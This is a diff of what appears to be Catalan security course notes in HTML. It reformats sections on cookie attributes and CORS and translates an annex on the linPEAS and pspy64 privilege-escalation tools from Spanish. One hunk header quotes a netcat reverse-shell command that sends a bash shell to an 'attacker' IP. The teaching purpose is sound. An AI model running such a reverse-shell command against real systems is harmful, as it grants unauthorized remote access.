@@ -221,25 +221,20 @@ Referrer-Policy: no-referrer
   <li> Referrer-Policy: Controla quanta informació de la URL d'origen s'envia en fer clic a un enllaç extern (no-referrer = no envia res).</li>
 </ul>
 
-    <h3>Us segur de http : cookies</h3>
+   <hr> <h3>Us segur de http : cookies  -> Capçaleres de seguretat en les cookies</h3>
     <p>La primera línia de seguretat son els <code>Path i Domain</code> , que permeten restringir on s'enviaran les cookies. A més a més 
       estan els atributs <code>SameSite, Secure i HttpOnly</code> .
     </p>
-    <h4>Path</h4>
-    <p> Restringeix les rutes del servidor per a les quals s'enviarà la cookie.</p>
-    <h4>Domain</h4>
-    <p>Determina a quins dominis i subdominis s'enviarà la cookie.</p> 
-    <h4>SameSite</h4>
-    <p>Pot ser <code>None, Lax i Strict</code> . En tornar a visitar una mateixa pàgina, Establix si la cookie es torna a enviar o no, depenent d'on (origen) es busque la pàgina.</p>
-    <h4>Secure</h4>
-    <p>Indica al client que la cookie sols s'enviarà a través de una comunicació segura (com https)</p>
-    <h4>HttpOnly</h4>
-    <p>Evita que el client puga accedir a la cookie des de javascript.</p>
+    <p> <strong>Path:</strong> Restringeix les rutes del servidor per a les quals s'enviarà la cookie.</p>
+    <p><strong>Domain:</strong> Determina a quins dominis i subdominis s'enviarà la cookie.</p> 
+    <p><strong>SameSite:</strong> Pot ser <code>None, Lax i Strict</code> . En tornar a visitar una mateixa pàgina, Establix si la cookie es torna a enviar o no, depenent d'on (origen) es busque la pàgina.</p>
+    <p><strong>Secure:</strong> Indica al client que la cookie sols s'enviarà a través de una comunicació segura (com https)</p>
+    <p><strong>HttpOnly:</strong> Evita que el client puga accedir a la cookie des de javascript.</p>
     <pre>Exemple de galeta
 Set-Cookie: session_id=abc123; Path=/; HttpOnly; Secure; SameSite=Lax
     </pre>
 
-      <h3>http Access Control (CORS)</h3>
+     <hr> <h3>http Access Control (CORS)</h3>
     <p>El CORS (Cross-Origin Resource Sharing) és un mecanisme de seguretat implementat als navegadors web que permet que un lloc web (el client) 
       sol·licite recursos a un servidor que es troba en un domini diferent (Cross Origin). 
       Sense CORS, els navegadors bloquejarien per defecte aquestes peticions per a evitar atacs de seguretat, com el "Cross-Site Request Forgery" (CSRF).</p>
@@ -1056,44 +1051,47 @@ nc 192.168.56.10 4444 -e /bin/bash   # ip de l'atacant</pre>
      <section>
       <h1>Annexos</h1>
      <h2>linpeas:</h2>
-     <p>En pentesting, la herramienta linPEAS (muchas veces escrita por error como limpeas) se utiliza para enumeración de escalada de 
-      privilegios en sistemas Linux.</p>
-     <h3>¿Qué hace linPEAS? </h3>     
-      <p>Es un script de auditoría que recopila automáticamente información del sistema para detectar posibles vectores de escalada de privilegios. 
-        No explota nada por sí mismo: te muestra pistas que luego el pentester analiza.</p>
-    <p>Forma parte del proyecto PEASS-ng (Privilege Escalation Awesome Scripts Suite).</p>
-     <p>Los resultados suelen estar codificados por colores, destacando en rojo/amarillo lo más crítico. </p>
-      <h3>¿En qué fase del pentest se usa? </h3>
-      <p>👉 Post-explotación, cuando ya tienes acceso como usuario normal y quieres ver si puedes elevar privilegios a root </p> 
-        <h3>  ¿Qué información busca? </h3>
-            <p>Entre otras cosas, linPEAS revisa: </p>
+
+    <p>En pentesting, l'eina linPEAS (que sovint s'escriu erròniament com a limpeas) s'utilitza per a enumerar possibles vies d'escalada de privilegis en sistemes Linux.</p>
+
+    <h3>Què fa linPEAS?</h3>
+    <p>És un script d'auditoria que recopila automàticament informació del sistema per a detectar possibles vectors d'escalada de privilegis. No explota res per si mateix: mostra indicis que, posteriorment, el pentester ha d'analitzar.</p>
+    <p>Forma part del projecte PEASS-ng (Privilege Escalation Awesome Scripts Suite).</p>
+    <p>Els resultats solen estar codificats per colors, que destaquen en roig i groc els elements més crítics.</p>
+
+    <h3>En quina fase del pentest s'utilitza?</h3>
+    <p>👉 Postexplotació, quan ja s'ha aconseguit accés al sistema com a usuari normal i es vol comprovar si és possible elevar els privilegis fins a obtindre els de l'usuari root.</p>
+
+    <h3>Quina informació busca?</h3>
+    <p>Entre altres coses, linPEAS revisa:</p>
     <ol>
-      <li>🔐 Permisos inseguros:  Archivos SUID/SGID,  Scripts o binarios modificables</li>
-      <li>👤 Configuración de usuarios : Usuarios con permisos elevados . Contraseñas en texto plano</li>
-      <li>⚙️ Servicios y procesos: Servicios corriendo como root , Binarios vulnerables</li>
-      <li>📦 Software vulnerable:  Versiones del kernel, Programas con exploits conocidos</li>
-      <li>🧠 Variables de entorno: PATH mal configurado, Credenciales expuestas</li>
-      <li>📁 Tareas programadas:  Cron jobs mal configurados</li>
+      <li>🔐 Permisos insegurs: fitxers SUID/SGID, scripts o binaris que es poden modificar.</li>
+      <li>👤 Configuració d'usuaris: usuaris amb permisos elevats i contrasenyes emmagatzemades en text pla.</li>
+      <li>⚙️ Serveis i processos: serveis que s'executen com a root i binaris vulnerables.</li>
+      <li>📦 Programari vulnerable: versions del nucli (kernel) i programes amb exploits coneguts.</li>
+      <li>🧠 Variables d'entorn: configuracions incorrectes de PATH i credencials exposades.</li>
+      <li>📁 Tasques programades: tasques de cron amb una configuració incorrecta.</li>
     </ol>
+
       <p>Altres eines similars :  LES, LinEnum</p>
 
       <h2>pspy  pspy64 </h2>
-      <p>   En un entorno de pentesting, pspy64 es una herramienta muy usada para enumeración de escalada de privilegios en sistemas Linux.
-    </p>
-        <h3>¿Qué es pspy64?
-    </h3>
-        <p>pspy64 es la versión 64 bits de pspy, una herramienta que permite monitorizar procesos en ejecución sin necesidad de privilegios root.
-    </p>
-    <p>🔑 Punto clave: no requiere permisos elevados para funcionar.     </p>
-      <h3>¿Qué hace exactamente?     </h3>
-    <ul>pspy64 observa en tiempo real:
-      <li>Procesos que se ejecutan</li>
-      <li>Comandos lanzados por otros usuarios</li>
-      <li>Tareas programadas (cron jobs)</li>
-      <li>Scripts que se ejecutan automáticamente</li>
-      <li>Binarios que se lanzan con sudo, SUID, o por root</li>
-    </ul>
+      
+    <p>En un entorn de pentesting, pspy64 és una eina molt utilitzada per a enumerar possibles vies d'escalada de privilegis en sistemes Linux.</p>
 
+    <h3>Què és pspy64?</h3>
+    <p>pspy64 és la versió de 64 bits de pspy, una eina que permet monitorar els processos en execució sense necessitat de disposar de privilegis de root.</p>
+    <p>🔑 Punt clau: no necessita permisos elevats per a funcionar.</p>
+
+    <h3>Què fa exactament?</h3>
+    <ul>
+      <li>Processos que s'executen.</li>
+      <li>Ordres executades per altres usuaris.</li>
+      <li>Tasques programades (cron jobs).</li>
+      <li>Scripts que s'executen automàticament.</li>
+      <li>Binaris que s'executen mitjançant sudo, amb permisos SUID o com a usuari root.</li>
+    </ul>
+    <p>pspy64 observa tota aquesta activitat en temps real.</p>
 
      </section> 
       
